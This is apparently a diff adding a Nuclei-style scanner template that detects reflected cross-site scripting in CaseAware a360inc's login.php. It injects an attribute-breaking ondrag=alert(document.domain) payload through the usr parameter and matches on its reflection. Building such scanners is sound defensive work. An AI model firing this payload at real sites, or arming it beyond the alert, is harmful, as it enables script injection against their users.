@@ -1,0 +1,29 @@
+id: caseaware-xss
+info:
+  name: CaseAware a360inc - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - caseaware
+  - a360inc
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/login.php?mid=0&usr=test%27%20draggable=true%20ondrag=alert(document.domain)%20value=%27p'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - value='test' draggable=true ondrag=alert(document.domain)
+    - CaseAware
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
